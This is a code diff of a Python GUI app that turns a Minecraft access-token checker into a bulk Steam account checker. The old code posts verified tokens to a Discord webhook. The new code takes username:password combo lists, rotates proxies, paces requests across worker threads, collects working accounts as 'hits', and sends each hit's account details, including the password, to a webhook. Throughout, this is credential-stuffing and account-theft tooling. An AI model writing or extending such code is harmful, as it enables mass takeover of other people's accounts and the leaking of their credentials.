-                session["single_msg"] = f"Verified {name} ({len(capes)} cape{'s' if len(capes) != 1 else ''})."
-                toast(f"Authorized as {name}!", "#059669")
-
-                if app_settings["webhook_enabled"] and webhook_cfg["url"]:
-                    ok, msg = send_discord_cv2_webhook(
-                        webhook_cfg["url"],
-                        category="Full Auto Check" if full_pipeline else "Single Token Check",
-                        display_name=name,
-                        account_id=uuid_str,
-                        token=tok,
-                        account_status="Authorized",
-                        hyp_res=session["results"]["Hypixel"] if full_pipeline else None,
-                        don_res=session["results"]["DonutSMP"] if full_pipeline else None,
-                        capes=capes,
-                        donut_stats=session["donut"],
-                        emojis=cv2_emojis,
-                        attach_token_file=app_settings["attach_token_file"],
-                    )
-                    if ok:
-                        session["single_msg"] += f" • {msg}"
-            except LoginError as err:
-                session["single_ok"] = False
-                session["single_msg"] = str(err)
-                toast(str(err), "#DC2626")
+                ok, _ = dispatch_cv2_reports("Single Check", account=acc)
+                if ok:
+                    single_state["msg"] += " • CV2 sent."
+            except SteamAPIError as err:
+                single_state["account"] = None
+                single_state["ok"] = False
+                single_state["msg"] = scrub_secrets(str(err), [steam_api_cfg["key"]])
+                toast(single_state["msg"], "#DC2626")
             finally:
-                session["single_busy"] = False
+                single_state["busy"] = False
                 render_shell_header()
                 render_active_screen()
 
-        threading.Thread(target=_worker, daemon=True).start()
+        threading.Thread(target=_w, daemon=True).start()
 
-    def clear_active_session(e=None):
-        session["token"] = None
-        session["name"] = None
-        session["uuid"] = None
-        session["capes"] = []
-        session["donut"] = {"available": False, "money_fmt": "Unavailable", "shards_fmt": "—"}
-        session["status"] = "Logged Out"
-        session["single_msg"] = ""
-        session["single_ok"] = None
-        session["results"]["Hypixel"] = ("IDLE", "Run Ban Check to test Hypixel.", "—", "—")
-        session["results"]["DonutSMP"] = ("IDLE", "Run Ban Check to test DonutSMP.", "—", "—")
-        if single_token_box_ref["ctrl"] is not None:
-            single_token_box_ref["ctrl"].value = ""
-        render_shell_header()
-        render_active_screen()
-        toast("Active session cleared.")
-
-    def run_multi_check(e=None):
-        if multi_state["active"]:
-            toast("Multi check is already running.", "#D97706")
+    def run_bulk_check(e=None):
+        if bulk_state["active"]:
+            toast("Bulk check is already running.", "#D97706")
             return
-        tokens = parse_tokens_from_text(multi_state["raw_input"])
-        if not tokens:
+
+        if bulk_state.get("file_entries"):
+            entries = list(bulk_state["file_entries"])
+        else:
+            entries = parse_bulk_steam_inputs(bulk_state["raw_input"])
+            # If user pasted a huge list directly, move it to file_entries & trim TextField preview so Android doesn't freeze
+            if len(entries) > 80:
+                bulk_state["file_entries"] = entries
+                bulk_state["raw_input"] = "\n".join(
+                    entries[:25] + [f"# ... (+{len(entries) - 25:,} more accounts queued)"]
+                )
+
+        if not entries:
             toast("Paste entries or import a .txt file first.", "#D97706")
             return
 
-        multi_state["active"] = True
-        multi_state["cancel"] = False
-        multi_state["processed"] = 0
-        multi_state["total"] = len(tokens)
-        multi_state["success"] = 0
-        multi_state["failed"] = 0
-        multi_state["results"] = []
-        multi_state["status_msg"] = f"Processing 0 / {len(tokens)}..."
+        bulk_state.update({
+            "active": True,
+            "cancel": False,
+            "total": len(entries),
+            "processed": 0,
+            "working": 0,
+            "failed": 0,
+            "total_games": 0,
+            "results": [],
+            "hits": [],
+            "status_msg": f"Starting bulk check for {len(entries):,} accounts...",
+        })
+        render_shell_header()
         render_active_screen()
 
-        def _worker():
+        def _w():
             try:
-                for idx, tok in enumerate(tokens, 1):
-                    if multi_state["cancel"]:
-                        multi_state["status_msg"] = f"Cancelled at {idx - 1} / {len(tokens)}."
-                        break
+                rot = build_active_rotator()
+                workers = max(1, min(16, int(app_settings.get("workers", 4) or 4)))
+                delay = max(0.0, float(app_settings.get("check_delay", 0.6) or 0.0))
+                timeout_s = int(app_settings.get("timeout", 20) or 20)
+                lvl_th = app_settings["level_threshold"]
+                paid_th = app_settings["paid_threshold"]
+                api_k = steam_api_cfg["key"]
+                px_u = proxy_cfg["url"]
 
-                    multi_state["status_msg"] = f"[{idx}/{len(tokens)}] Checking authorization..."
-                    render_active_screen()
-                    try:
-                        name, uuid_str, capes = fetch_profile(tok)
-                    except LoginError as err:
-                        multi_state["failed"] += 1
-                        multi_state["processed"] += 1
-                        multi_state["results"].insert(
-                            0,
-                            {"ok": False, "name": f"Entry #{idx}", "uuid": "—", "detail": str(err), "capes": [], "money": "—"},
-                        )
+                work_q = queue.Queue()
+                for idx, raw_line in enumerate(entries, 1):
+                    work_q.put((idx, raw_line))
+
+                state_lock = threading.Lock()
+                pace_lock = threading.Lock()
+                pace_state = {"next_slot": 0.0}
+                ui_state = {"last_refresh": 0.0}
+
+                def _maybe_refresh_ui(force=False):
+                    now = time.monotonic()
+                    if force or (now - ui_state["last_refresh"]) >= 0.35:
+                        ui_state["last_refresh"] = now
                         render_active_screen()
-                        continue
 
-                    donut_info = fetch_donut_stats(name, donut_pool)
-                    multi_state["success"] += 1
-                    multi_state["processed"] += 1
+                def _sleep_cancelable(seconds):
+                    end_t = time.monotonic() + seconds
+                    while not bulk_state["cancel"]:
+                        rem = end_t - time.monotonic()
+                        if rem <= 0:
+                            break
+                        time.sleep(min(0.1, rem))
 
-                    entry = {
-                        "name": name,
-                        "uuid": uuid_str,
-                        "token": tok,
-                        "capes": capes,
-                        "donut_money": donut_info.get("money_fmt", "Unavailable"),
-                        "donut_shards": donut_info.get("shards_fmt", "—"),
-                        "hypixel_tag": "IDLE",
-                        "hypixel_detail": "Not checked yet.",
-                        "donut_tag": "IDLE",
-                        "donut_detail": "Not checked yet.",
-                        "saved_at": time.strftime("%d %b • %I:%M %p"),
-                    }
-                    upsert_saved_entry(entry)
-                    if app_settings["webhook_enabled"] and webhook_cfg["url"] and app_settings["multi_send_each"]:
-                        send_discord_cv2_webhook(
-                            webhook_cfg["url"],
-                            category=f"Multi Check ({idx}/{len(tokens)})",
-                            display_name=name,
-                            account_id=uuid_str,
-                            token=tok,
-                            account_status="Authorized",
-                            capes=capes,
-                            donut_stats=donut_info,
-                            emojis=cv2_emojis,
-                            attach_token_file=app_settings["attach_token_file"],
-                        )
-                    multi_state["results"].insert(
-                        0,
-                        {
-                            "ok": True,
-                            "name": name,
-                            "uuid": uuid_str,
-                            "capes": capes,
-                            "money": donut_info.get("money_fmt", "Unavailable"),
-                            "detail": f"{len(capes)} cape(s) • Donut: {donut_info.get('money_fmt', 'Unavailable')}",
-                        },
-                    )
-                    if len(multi_state["results"]) > 40:
-                        multi_state["results"].pop()
-                    render_active_screen()
+                def _worker_loop():
+                    while not bulk_state["cancel"]:
+                        try:
+                            idx, raw_line = work_q.get_nowait()
+                        except queue.Empty:
+                            break
 
-                if not multi_state["cancel"]:
-                    multi_state["status_msg"] = (
-                        f"Completed: {multi_state['success']} authorized, {multi_state['failed']} failed."
-                    )
-                    toast(
-                        f"Multi check done: {multi_state['success']}/{multi_state['total']} valid.",
-                        "#059669",
-                    )
+                        try:
+                            # Global pacing across workers without blocking result collection
+                            if delay > 0:
+                                with pace_lock:
+                                    now_m = time.monotonic()
+                                    wait_s = max(0.0, pace_state["next_slot"] - now_m)
+                                    pace_state["next_slot"] = max(now_m, pace_state["next_slot"]) + delay
+                                if wait_s > 0:
+                                    _sleep_cancelable(wait_s)
+                                    if bulk_state["cancel"]:
+                                        break
 
-                if app_settings["webhook_enabled"] and webhook_cfg["url"]:
-                    send_discord_cv2_webhook(
-                        webhook_cfg["url"],
-                        category="Multi Token Check",
-                        account_status="Batch Completed",
-                        batch_stats={
-                            "processed": multi_state["processed"],
-                            "success": multi_state["success"],
-                            "failed": multi_state["failed"],
-                        },
-                        emojis=cv2_emojis,
-                        attach_token_file=False,
+                            combo = parse_combo_credentials(raw_line)
+                            label = combo[0] if combo else raw_line[:24]
+                            try:
+                                acc = check_steam_account(
+                                    raw_line,
+                                    api_key=api_k,
+                                    use_cache=True,
+                                    proxy_url=rot.next(),
+                                    timeout=timeout_s,
+                                    level_threshold=lvl_th,
+                                    paid_threshold=paid_th,
+                                )
+                                saved_db.save_account(acc)
+                                g_prev = (
+                                    ", ".join(acc["games_names"][:4]) + ("..." if len(acc["games_names"]) > 4 else "")
+                                    if acc["games_names"]
+                                    else acc["games_note"]
+                                )
+                                item = {
+                                    "ok": True,
+                                    "has_value": bool(acc.get("has_value")),
+                                    "username": acc.get("username", ""),
+                                    "password": acc.get("password", ""),
+                                    "name": acc["persona_name"],
+                                    "sid": acc["steamid64"] or "—",
+                                    "games": acc["games_count"],
+                                    "games_list": acc.get("games_list", []),
+                                    "names": acc["games_names"],
+                                    "plan": acc.get("plan", ""),
+                                    "guard": acc.get("guard", "N/A"),
+                                    "preview": f"{acc.get('plan', '')} • {g_prev}" if acc.get("plan") else g_prev,
+                                }
+                                # Send individual Accountinfo.txt CV2 webhook for each working hit asynchronously
+                                threading.Thread(
+                                    target=lambda a=acc: dispatch_cv2_reports("Bulk Hit", account=a),
+                                    daemon=True,
+                                ).start()
+                            except Exception as err:
+                                item = {
+                                    "ok": False,
+                                    "has_value": False,
+                                    "username": combo[0] if combo else "",
+                                    "password": "",
+                                    "name": label,
+                                    "sid": "—",
+                                    "games": 0,
+                                    "games_list": [],
+                                    "names": [],
+                                    "plan": "",
+                                    "guard": "—",
+                                    "preview": scrub_secrets(str(err), [api_k, px_u]),
+                                }
+
+                            with state_lock:
+                                bulk_state["processed"] += 1
+                                if item["ok"]:
+                                    bulk_state["working"] += 1
+                                    bulk_state["total_games"] += item["games"]
+                                    bulk_state["hits"].append(item)
+                                else:
+                                    bulk_state["failed"] += 1
+                                bulk_state["results"].insert(0, item)
+                                if len(bulk_state["results"]) > 60:
+                                    bulk_state["results"].pop()
+                                bulk_state["status_msg"] = (
+                                    f"[{bulk_state['processed']:,}/{len(entries):,}] "
+                                    f"{bulk_state['working']} hits • {bulk_state['failed']} bad/err • "
+                                    f"{bulk_state['total_games']} games"
+                                )
+                                force_first = (bulk_state["processed"] == 1) or item["ok"]
+                            _maybe_refresh_ui(force=force_first)
+                        finally:
+                            work_q.task_done()
+
+                threads = [
+                    threading.Thread(target=_worker_loop, daemon=True)
+                    for _ in range(min(workers, len(entries)))
+                ]
+                for t in threads:
+                    t.start()
+                for t in threads:
+                    t.join()
+
+                if bulk_state["cancel"]:
+                    bulk_state["status_msg"] = (
+                        f"Stopped at {bulk_state['processed']:,} / {len(entries):,} • "
+                        f"{bulk_state['working']} hits • {bulk_state['failed']} bad/err."
                     )
+                    toast(f"Stopped at {bulk_state['processed']:,}/{len(entries):,}.", "#D97706")
+                else:
+                    bulk_state["status_msg"] = (
+                        f"Done! {bulk_state['working']} working • {bulk_state['failed']} failed • "
+                        f"{bulk_state['total_games']} total games."
+                    )
+                    toast(f"Bulk complete: {bulk_state['working']}/{bulk_state['total']} working!", "#059669")
+
+                dispatch_cv2_reports(
+                    "Bulk Check",
+                    batch_stats={
+                        "processed": bulk_state["processed"],
+                        "working": bulk_state["working"],
+                        "failed": bulk_state["failed"],
+                        "total_games": bulk_state["total_games"],
+                    },
+                )
             finally:
-                multi_state["active"] = False
-                multi_state["cancel"] = False
+                bulk_state["active"] = False
+                bulk_state["cancel"] = False
+                render_shell_header()
                 render_active_screen()
 
-        threading.Thread(target=_worker, daemon=True).start()
+        threading.Thread(target=_w, daemon=True).start()
 
-    def cancel_multi_check(e=None):
-        if multi_state["active"]:
-            multi_state["cancel"] = True
-            multi_state["status_msg"] = "Cancelling after current entry..."
-            render_active_screen()
-
-    def run_ban_check(e=None):
-        if not session["token"] or not session["name"]:
-            toast("Authorize an account in Single Check first.", "#D97706")
-            switch_tab(0)
-            return
-        if session["ban_busy"]:
-            return
-
-        session["ban_busy"] = True
-        session["results"]["Hypixel"] = ("CHECKING", "Connecting to mc.hypixel.net...", "—", "—")
-        session["results"]["DonutSMP"] = ("CHECKING", "Connecting to donutsmp.net...", "—", "—")
-        render_active_screen()
-
-        def _worker():
-            try:
-                for label, host, port in DEFAULT_SERVERS:
-                    tag, detail, proto, ping = smart_check_server(
-                        label,
-                        host,
-                        port,
-                        session["name"],
-                        session["uuid"],
-                        session["token"],
-                    )
-                    session["results"][label] = (tag, detail, proto, ping)
-                    render_active_screen()
-
-                # Refresh DonutSMP stats via 15-slot auto-failover pool if unbanned
-                if session["results"]["DonutSMP"][0] == "UNBANNED":
-                    session["donut"] = fetch_donut_stats(session["name"], donut_pool)
-
-                save_current_to_vault(silent=True)
-                toast("Ban check completed!", "#059669")
-
-                if app_settings["webhook_enabled"] and webhook_cfg["url"]:
-                    ok, msg = send_discord_cv2_webhook(
-                        webhook_cfg["url"],
-                        category="Ban Check",
-                        display_name=session["name"],
-                        account_id=session["uuid"],
-                        token=session["token"],
-                        account_status="Ban Check Complete",
-                        hyp_res=session["results"]["Hypixel"],
-                        don_res=session["results"]["DonutSMP"],
-                        capes=session["capes"],
-                        donut_stats=session["donut"],
-                        emojis=cv2_emojis,
-                        attach_token_file=app_settings["attach_token_file"],
-                    )
-                    if ok:
-                        toast(msg, "#4F46E5")
-            finally:
-                session["ban_busy"] = False
-                render_active_screen()
-
-        threading.Thread(target=_worker, daemon=True).start()
-
-    def run_custom_ban_check(e=None):
-        if not session["token"] or not session["name"]:
-            toast("Authorize an account in Single Check first.", "#D97706")
-            switch_tab(0)
-            return
-        raw = (session["custom_host"] or "").strip()
-        if not raw:
-            toast("Enter a server IP first.", "#D97706")
-            return
-        if ":" in raw:
-            host, port_s = raw.rsplit(":", 1)
-            port = int(port_s) if port_s.isdigit() else 25565
-        else:
-            host, port = raw, 25565
-
-        session["results"]["Custom"] = ("CHECKING", f"Probing {host}:{port}...", "—", "—")
-        render_active_screen()
-
-        def _worker():
-            tag, detail, proto, ping = smart_check_server(
-                host, host, port, session["name"], session["uuid"], session["token"]
-            )
-            session["results"]["Custom"] = (tag, detail, proto, ping)
-            render_active_screen()
-            toast(f"{host}: {tag}", "#059669" if tag == "UNBANNED" else "#DC2626")
-
-        threading.Thread(target=_worker, daemon=True).start()
-
-    # ===================== SCREEN BUILDERS =====================
-    def build_single_screen():
+    # ===================== SCREENS =====================
+    def build_check_screen():
         th = T()
-        logged = bool(session["token"] and session["name"])
-        raw_uuid = (session["uuid"] or "").replace("-", "")
-        avatar_ctrl = (
-            ft.Image(
-                src=f"https://mc-heads.net/avatar/{raw_uuid}/128",
-                width=56,
-                height=56,
-                border_radius=16,
-                fit=ft.ImageFit.COVER,
-            )
-            if logged
-            else ft.Icon(ICONS.PERSON_OUTLINE, color="#FFFFFF", size=28)
-        )
-
-        capes = session["capes"]
-        capes_text = ", ".join(capes[:4]) + ("..." if len(capes) > 4 else "") if capes else "None"
-        money_fmt = session["donut"].get("money_fmt", "Unavailable")
+        acc = single_state["account"]
+        g_names = acc["games_names"] if acc else []
 
         hero = glass_card(
             ft.Column(
@@ -2086,27 +2975,37 @@ def main(page: ft.Page):
                     ft.Row(
                         [
                             ft.Container(
-                                width=58,
-                                height=58,
-                                border_radius=16,
+                                width=64,
+                                height=64,
+                                border_radius=18,
                                 bgcolor="#2EFFFFFF",
-                                border=ft.border.all(1.5, "#66FFFFFF"),
+                                border=ft.border.all(2, "#80FFFFFF"),
                                 alignment=ft.alignment.center,
-                                content=avatar_ctrl,
+                                shadow=ft.BoxShadow(blur_radius=16, color="#40000000", offset=ft.Offset(0, 4)),
+                                content=(
+                                    ft.Image(src=acc["avatar"], width=60, height=60, border_radius=16, fit=ft.ImageFit.COVER)
+                                    if (acc and acc.get("avatar"))
+                                    else ft.Icon(ICONS.SPORTS_ESPORTS, color="#FFFFFF", size=32)
+                                ),
                             ),
                             ft.Column(
                                 [
                                     ft.Text(
-                                        session["name"] or "Single Token Check",
-                                        size=18,
+                                        acc["persona_name"] if acc else "Steam Account Check",
+                                        size=19,
                                         weight=ft.FontWeight.BOLD,
                                         color="#FFFFFF",
                                     ),
                                     ft.Text(
-                                        session["uuid"] or "Authorize an account to inspect profile & stats",
+                                        acc["steamid64"] if acc else "Verify working status, games count & names",
                                         size=11,
-                                        color="#E0E7FF",
-                                        selectable=logged,
+                                        color="#E0F2FE",
+                                        selectable=bool(acc),
+                                    ),
+                                    ft.Text(
+                                        f"Checked: {acc['checked_at']}" if acc else "Keyless XML + Anti-429 Engine Ready",
+                                        size=10,
+                                        color="#BAE6FD",
                                     ),
                                 ],
                                 spacing=2,
@@ -2119,26 +3018,28 @@ def main(page: ft.Page):
                         [
                             ft.Container(
                                 expand=True,
-                                bgcolor="#24FFFFFF",
-                                border_radius=12,
+                                bgcolor="#26FFFFFF",
+                                border_radius=14,
                                 padding=10,
+                                border=ft.border.all(1, "#33FFFFFF"),
                                 content=ft.Column(
                                     [
-                                        ft.Text("CAPES", size=10, color="#E0E7FF", weight=ft.FontWeight.W_600),
-                                        ft.Text(f"{len(capes)} Cape{'s' if len(capes) != 1 else ''}", size=13, color="#FFFFFF", weight=ft.FontWeight.BOLD),
+                                        ft.Text("ACCOUNT STATUS", size=9, color="#E0F2FE", weight=ft.FontWeight.BOLD),
+                                        ft.Text("WORKING" if acc else "READY", size=14, color="#FFFFFF", weight=ft.FontWeight.BOLD),
                                     ],
                                     spacing=2,
                                 ),
                             ),
                             ft.Container(
                                 expand=True,
-                                bgcolor="#24FFFFFF",
-                                border_radius=12,
+                                bgcolor="#26FFFFFF",
+                                border_radius=14,
                                 padding=10,
+                                border=ft.border.all(1, "#33FFFFFF"),
                                 content=ft.Column(
                                     [
-                                        ft.Text("DONUT MONEY", size=10, color="#E0E7FF", weight=ft.FontWeight.W_600),
-                                        ft.Text(money_fmt, size=13, color="#FFFFFF", weight=ft.FontWeight.BOLD),
+                                        ft.Text("OWNED GAMES", size=9, color="#E0F2FE", weight=ft.FontWeight.BOLD),
+                                        ft.Text(str(acc["games_count"]) if acc else "—", size=14, color="#FFFFFF", weight=ft.FontWeight.BOLD),
                                     ],
                                     spacing=2,
                                 ),
@@ -2152,425 +3053,482 @@ def main(page: ft.Page):
             gradient=ft.LinearGradient(
                 begin=ft.alignment.top_left,
                 end=ft.alignment.bottom_right,
-                colors=th["hero_ok_grad"] if logged else th["hero_grad"],
+                colors=th["hero_ok_grad"] if acc else th["hero_grad"],
             ),
-            border_color="#44FFFFFF",
+            border_color="#4DFFFFFF",
         )
 
-        tok_input = glass_input(
-            "Authorized Access Token",
-            hint="Paste OAuth access token...",
-            password=True,
-            prefix_icon=ICONS.KEY,
+        inp = glass_input(
+            "SteamID64 / Profile URL / Vanity / username:password",
+            value=single_state["input_text"],
+            hint="e.g. 76561197960287930 or steamcommunity.com/id/gabelogannewell",
+            prefix_icon=ICONS.SEARCH,
+            on_change=lambda e: single_state.__setitem__("input_text", e.control.value or ""),
         )
-        single_token_box_ref["ctrl"] = tok_input
 
-        feedback_box = ft.Container(visible=False)
-        if session["single_msg"]:
-            fb_bg = "#1F10B981" if session["single_ok"] is True else ("#1FEF4444" if session["single_ok"] is False else "#1F0EA5E9")
-            fb_fg = "#10B981" if session["single_ok"] is True else ("#EF4444" if session["single_ok"] is False else "#0EA5E9")
-            feedback_box = ft.Container(
-                bgcolor=fb_bg,
-                border_radius=12,
-                padding=10,
-                border=ft.border.all(1, fb_fg),
+        fb = ft.Container(visible=False)
+        if single_state["msg"]:
+            c = "#10B981" if single_state["ok"] is True else ("#EF4444" if single_state["ok"] is False else "#0EA5E9")
+            fb_icon = ICONS.CHECK_CIRCLE if single_state["ok"] is True else (ICONS.ERROR_OUTLINE if single_state["ok"] is False else ICONS.HOURGLASS_TOP)
+            fb = ft.Container(
+                bgcolor=f"#1F{c[1:]}",
+                border_radius=13,
+                padding=11,
+                border=ft.border.all(1, c),
+                animate=ft.Animation(220, "easeOut"),
                 content=ft.Row(
                     [
-                        ft.Icon(
-                            ICONS.CHECK_CIRCLE if session["single_ok"] is True else (ICONS.ERROR_OUTLINE if session["single_ok"] is False else ICONS.HOURGLASS_TOP),
-                            color=fb_fg,
-                            size=16,
-                        ),
-                        ft.Text(session["single_msg"], size=12, color=th["text_primary"], expand=True),
+                        ft.Icon(fb_icon, color=c, size=17),
+                        ft.Text(single_state["msg"], size=12, color=th["text_primary"], expand=True),
                     ],
                     spacing=8,
                 ),
             )
 
-        input_card = glass_card(
-            ft.Column(
-                [
-                    tok_input,
-                    gradient_btn(
-                        "Full Check (Auth → Bans → Report)" if not session["single_busy"] else "Running Full Check...",
-                        ICONS.BOLT,
-                        ["#059669", "#10B981", "#06B6D4"],
-                        lambda _: run_single_check(full_pipeline=True),
-                        loading=session["single_busy"],
-                    ),
-                    gradient_btn(
-                        "Verify Single Account" if not session["single_busy"] else "Verifying...",
-                        ICONS.VERIFIED_USER,
-                        ["#4F46E5", "#2563EB"],
-                        lambda _: run_single_check(full_pipeline=False),
-                        loading=session["single_busy"],
-                    ),
-                    feedback_box,
+        # Live filterable Games List inside the Owned Games card (no keyboard focus loss!)
+        games_col = ft.Column(spacing=5)
+
+        def populate_games():
+            games_col.controls.clear()
+            q = (single_state["game_query"] or "").strip().lower()
+            if acc and g_names:
+                filtered = [g for g in g_names if q in g.lower()] if q else g_names
+                if not filtered:
+                    games_col.controls.append(ft.Text(f"No games matching '{single_state['game_query']}'.", size=12, color=th["text_muted"]))
+                else:
+                    for i, gname in enumerate(filtered[:60], 1):
+                        games_col.controls.append(
+                            ft.Container(
+                                bgcolor=th["surface_subtle"],
+                                border_radius=10,
+                                padding=ft.padding.symmetric(horizontal=10, vertical=7),
+                                content=ft.Row(
+                                    [
+                                        ft.Text(f"{i:02d}", size=10, weight=ft.FontWeight.BOLD, color=th["accent"]),
+                                        ft.Text(gname, size=12, color=th["text_primary"], expand=True),
+                                    ],
+                                    spacing=8,
+                                ),
+                            )
+                        )
+                    if len(filtered) > 60:
+                        games_col.controls.append(
+                            ft.Text(f"...and {len(filtered) - 60} more games (tap Export Games for full list).", size=11, color=th["accent"])
+                        )
+            elif acc:
+                games_col.controls.append(ft.Text(acc["games_note"], size=12, color=th["text_muted"]))
+            else:
+                games_col.controls.append(
                     ft.Row(
                         [
-                            ft.ElevatedButton(
-                                "Save",
-                                icon=ICONS.SAVE,
-                                bgcolor=th["accent_soft"],
-                                color=th["accent"],
-                                expand=True,
-                                on_click=lambda _: save_current_to_vault(silent=False),
-                            ),
-                            ft.ElevatedButton(
-                                "Clear",
-                                icon=ICONS.DELETE_OUTLINE,
-                                bgcolor="#1FEF4444",
-                                color="#EF4444",
-                                expand=True,
-                                on_click=clear_active_session,
-                            ),
+                            ft.Icon(ICONS.VIDEOGAME_ASSET_OFF, size=18, color=th["text_muted"]),
+                            ft.Text("Game names will appear here after checking an account.", size=12, color=th["text_muted"], expand=True),
                         ],
-                        spacing=10,
-                    ),
-                ],
-                spacing=10,
-            )
+                        spacing=8,
+                    )
+                )
+
+        populate_games()
+
+        def on_game_search(e):
+            single_state["game_query"] = e.control.value or ""
+            populate_games()
+            page.update()
+
+        game_search_box = glass_input(
+            "Filter Owned Games",
+            value=single_state["game_query"],
+            hint="Search game name...",
+            prefix_icon=ICONS.FILTER_LIST,
+            on_change=on_game_search,
         )
 
-        details_card = glass_card(
-            ft.Column(
+        metrics_card = ft.Container(visible=False)
+        if acc:
+            notable_list = acc.get("notable_games") or []
+            lvl_val = str(acc["level"]) if acc.get("level", -1) >= 0 else "N/A"
+            vac_val = str(acc["vac_bans"]) if acc.get("vac_bans", -1) >= 0 else "N/A"
+            metric_children = [
+                ft.Row(
+                    [
+                        stat_tile("GUARD", str(acc.get("guard", "N/A")), "#F59E0B" if acc.get("guard") not in ("None", "N/A") else "#10B981", icon=ICONS.SHIELD),
+                        stat_tile("LEVEL", lvl_val, "#38BDF8", icon=ICONS.STAR_OUTLINE),
+                        stat_tile("COUNTRY", str(acc.get("country", "N/A")), icon=ICONS.PUBLIC),
+                    ],
+                    spacing=6,
+                ),
+                ft.Row(
+                    [
+                        stat_tile("VAC BANS", vac_val, "#EF4444" if acc.get("vac_bans", 0) > 0 else "#10B981", icon=ICONS.GAVEL),
+                        stat_tile("TRADE BAN", str(acc.get("trade_ban", "N/A")), "#EF4444" if acc.get("trade_ban") == "Yes" else "#10B981", icon=ICONS.SWAP_HORIZ),
+                        stat_tile("LIMITED", str(acc.get("limited", "N/A")), icon=ICONS.LOCK_OUTLINE),
+                    ],
+                    spacing=6,
+                ),
+            ]
+            if notable_list:
+                pills = [
+                    ft.Container(
+                        bgcolor="#26F59E0B",
+                        border=ft.border.all(1, "#66F59E0B"),
+                        border_radius=999,
+                        padding=ft.padding.symmetric(horizontal=9, vertical=4),
+                        content=ft.Text(
+                            f"⭐ {ng['name']} ({format_playtime(ng.get('playtime', 0))})",
+                            size=11,
+                            weight=ft.FontWeight.BOLD,
+                            color="#FBBF24" if theme_state["name"] == "dark" else "#B45309",
+                        ),
+                    )
+                    for ng in notable_list[:10]
+                ]
+                metric_children.extend([
+                    ft.Divider(height=1, color=th["divider"]),
+                    section_label("NOTABLE GAMES", ICONS.STAR),
+                    ft.Row(pills, wrap=True, spacing=6, run_spacing=6),
+                ])
+            top5 = [g for g in (acc.get("games_list") or []) if g.get("playtime", 0) > 0][:5]
+            if top5:
+                top_str = " · ".join(f"{g['name']} ({format_playtime(g['playtime'])})" for g in top5)
+                metric_children.append(ft.Text(f"Top Played: {top_str}", size=11, color=th["text_secondary"]))
+            metrics_card = glass_card(ft.Column(metric_children, spacing=8), padding=14)
+
+        stats_card = ft.Container(visible=False)
+        if acc:
+            st_data = acc.get("stats") or {}
+            cls_data = acc.get("classification") or {}
+            paid_c = st_data.get("paid_count", 0)
+            free_c = st_data.get("free_count", 0)
+            unk_c = st_data.get("unknown_count", 0)
+            tot_g = max(1, paid_c + free_c + unk_c)
+            paid_ratio = paid_c / tot_g
+            paid_list = st_data.get("paid_games") or []
+            free_list = st_data.get("free_games") or []
+            unk_list = st_data.get("unknown_games") or []
+
+            def _preview_rows(items, accent_col):
+                if not items:
+                    return [ft.Text("None verified", size=11, color=th["text_muted"])]
+                out_r = []
+                for g in items[:8]:
+                    out_r.append(
+                        ft.Row(
+                            [
+                                ft.Text(g["name"], size=11, color=th["text_primary"], expand=True),
+                                ft.Text(format_playtime(g.get("playtime", 0)), size=10, color=accent_col, weight=ft.FontWeight.BOLD),
+                            ],
+                            spacing=6,
+                        )
+                    )
+                if len(items) > 8:
+                    out_r.append(ft.Text(f"+{len(items) - 8} more (see Accountinfo.txt)", size=10, color=th["text_muted"]))
+                return out_r
+
+            stats_card = glass_card(
+                ft.Column(
+                    [
+                        ft.Row(
+                            [
+                                section_label("💎 ACCOUNT STATISTICS", ICONS.ANALYTICS),
+                                badge_pill(cls_data.get("label", "Basic"), ok=True if cls_data.get("label") != "Basic" else None),
+                            ],
+                            alignment=ft.MainAxisAlignment.SPACE_BETWEEN,
+                        ),
+                        ft.Text(cls_data.get("criteria_text", ""), size=10, color=th["text_muted"]),
+                        ft.Row(
+                            [
+                                stat_tile("PAID", str(paid_c), "#38BDF8", icon=ICONS.DIAMOND),
+                                stat_tile("FREE", str(free_c), "#10B981", icon=ICONS.CARD_GIFTCARD),
+                                stat_tile("UNKNOWN", str(unk_c), "#F59E0B", icon=ICONS.HELP_OUTLINE),
+                            ],
+                            spacing=6,
+                        ),
+                        ft.Row(
+                            [
+                                stat_tile("TOTAL TIME", format_playtime(st_data.get("total_playtime", 0)), icon=ICONS.SCHEDULE),
+                                stat_tile("PLAYED", f"{st_data.get('played_games_count', 0)}/{acc['games_count']}", icon=ICONS.PLAY_CIRCLE_OUTLINE),
+                            ],
+                            spacing=6,
+                        ),
+                        ft.ProgressBar(value=paid_ratio, color="#38BDF8", bgcolor="#2610B981", border_radius=8),
+                        ft.Divider(height=1, color=th["divider"]),
+                        ft.Text(f"💎 PAID GAMES ({paid_c} • {format_playtime(st_data.get('paid_playtime', 0))})", size=11, weight=ft.FontWeight.BOLD, color="#38BDF8"),
+                        *_preview_rows(paid_list, "#38BDF8"),
+                        ft.Divider(height=1, color=th["divider"]),
+                        ft.Text(f"🆓 FREE-TO-PLAY GAMES ({free_c} • {format_playtime(st_data.get('free_playtime', 0))})", size=11, weight=ft.FontWeight.BOLD, color="#10B981"),
+                        *_preview_rows(free_list, "#10B981"),
+                        *(
+                            [
+                                ft.Divider(height=1, color=th["divider"]),
+                                ft.Text(f"❓ UNKNOWN CLASSIFICATION ({unk_c})", size=11, weight=ft.FontWeight.BOLD, color="#F59E0B"),
+                                *_preview_rows(unk_list, "#F59E0B"),
+                            ]
+                            if unk_list
+                            else []
+                        ),
+                        ft.Text(
+                            "Informational library stats only — not a monetary or resale valuation.",
+                            size=9,
+                            color=th["text_muted"],
+                            italic=True,
+                        ),
+                    ],
+                    spacing=7,
+                ),
+                padding=14,
+            )
+
+        games_card_items = [
+            ft.Row(
                 [
                     ft.Row(
                         [
-                            ft.Text("Account Details", size=14, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
-                            badge_pill(session["status"], "UNBANNED" if logged else "IDLE"),
+                            ft.Icon(ICONS.GAMES, color=th["accent"], size=18),
+                            ft.Text(f"Owned Games ({acc['games_count'] if acc else 0})", size=14, weight=ft.FontWeight.BOLD, color=th["text_primary"]),
                         ],
-                        alignment=ft.MainAxisAlignment.SPACE_BETWEEN,
+                        spacing=6,
                     ),
-                    ft.Divider(height=1, color=th["divider"]),
-                    ft.Row(
-                        [
-                            ft.Text("Capes", size=12, color=th["text_muted"], weight=ft.FontWeight.W_600),
-                            ft.Text(f"{len(capes)} • {capes_text}", size=12, color=th["text_primary"], expand=True, text_align=ft.TextAlign.RIGHT),
-                        ]
+                    badge_pill(acc["visibility"] if acc else "IDLE", ok=True if (acc and acc["visibility"] == "Public") else None),
+                ],
+                alignment=ft.MainAxisAlignment.SPACE_BETWEEN,
+            ),
